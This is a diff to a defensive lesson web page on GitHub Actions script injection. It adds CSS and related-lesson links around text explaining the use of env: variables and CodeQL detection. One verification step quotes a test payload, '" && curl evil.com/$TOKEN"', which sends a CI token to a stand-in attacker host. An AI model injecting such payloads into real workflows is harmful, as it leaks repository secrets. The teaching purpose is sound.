@@ -178,6 +178,10 @@
   .tags { display: flex; gap: 8px; flex-wrap: wrap; margin: 16px 0; }
   .tag { background: rgba(0,229,255,0.1); color: var(--accent); padding: 2px 8px; border-radius: var(--r-sm); font-size: var(--fs-2xs); }
   .related { margin-top: 32px; }
+  .related-list { list-style: none; padding: 0; margin: 8px 0 0; }
+  .related-list li { padding: 6px 0; border-bottom: 1px solid rgba(127,127,127,.18); }
+  .related-list li:last-child { border-bottom: 0; }
+  .related-list .n { color: var(--fg-3); font-size: var(--fs-2xs); margin-left: 8px; }
   .related a { display: block; padding: 8px 0; border-bottom: 1px solid rgba(0,229,255,0.1); }
   .back { margin-top: 32px; font-size: var(--fs-xs); }
 </style>
@@ -211,6 +215,12 @@
     ISSUE_TITLE: ${{ github.event.issue.title }}</code></pre><h3>CodeQL 检测规则</h3><p>GitHub CodeQL 的 "Code injection" 规则（<code>cs/code-injection</code>）会自动检测此类问题。触发条件：</p><ul><li><code>${{ }}</code> 表达式出现在 <code>run:</code> 脚本中</li><li>表达式来源是用户可控的上下文（<code>github.event.issue.body</code>, <code>github.event.pull_request.title</code>, <code>github.event.comment.body</code> 等）</li><li>评级：<strong>critical</strong></li></ul><h2>Lesson</h2><h2>Verification</h2><ol><li>Create a workflow with <code>run: echo ${{ github.event.issue.title }}</code> — confirm CodeQL alerts on code injection</li><li>Refactor to use <code>env: { TITLE: ${{ github.event.issue.title }} }</code> + <code>run: echo "$TITLE"</code> — confirm alert clears</li><li>Test with a malicious payload in issue title containing <code>" &amp;&amp; curl evil.com/$TOKEN"</code> — confirm env quoting prevents injection</li><li>Verify CodeQL cs/code-injection rule is not dismissed as false positive in the PR</li></ol><ul><li>任何时候 <code>${{ }}</code> 的值来自用户输入（issue body、PR title、comment 等），都必须通过 <code>env:</code> 间接传递</li><li>安全原则：<code>run:</code> 脚本中只使用字面量和环境变量，不内联表达式</li><li>CodeQL 的 cs/code-injection 规则是可靠的——不要 dismiss 为 false positive</li><li>这条规则适用于所有 workflow 类型，包括 <code>issue_comment</code>、<code>issues</code>、<code>pull_request</code>、<code>discussion</code> 等事件</li></ul>
 </div>
 <div class="section"><h2>Source</h2><p><a href="https://github.com/Ikalus1988/MisakaNet/blob/main/lessons/core/github-actions-code-injection.md">View on GitHub →</a></p></div>
+<div class="section related"><h2>Related lessons</h2><ul class="related-list">
+  <li><a href="/lessons/codeql-alert-dismissal-false-positive/">Dismiss CodeQL False Positive Alerts</a><span class="n">security</span></li>
+  <li><a href="/lessons/github-token-cannot-push-workflow-files/">GITHUB_TOKEN cannot push changes to .github/workflows/** — your bot job will fail at push time</a><span class="n">devops</span></li>
+  <li><a href="/lessons/ci-push-triggered-bot-races-generated-artifact/">Push-triggered bot workflow races itself: `|| true` hides rebase conflict and leaves detached HEAD</a><span class="n">devops</span></li>
+  <li><a href="/lessons/docker-multi-stage-build-oom-killed-with-exit-code-137-on-github-actions/">Docker multi-stage build OOM-killed with exit code 137 on GitHub Actions</a><span class="n">devops</span></li>
+  <li><a href="/lessons/issue-comment-newbie-welcome/">Auto-Welcome Newcomers via issue_comment Event</a><span class="n">automation</span></li></ul></div>
 <div class="section"><h2>Search</h2><p><a href="/search/?q=GitHub Actions Script Injection — Use env Variables Instead of Inline Interpolation">Find related lessons →</a></p></div>
 <div class="back"><a href="/">← Back to MisakaNet</a> · <a href="/search/">Search lessons</a></div>
 <footer class="footer">
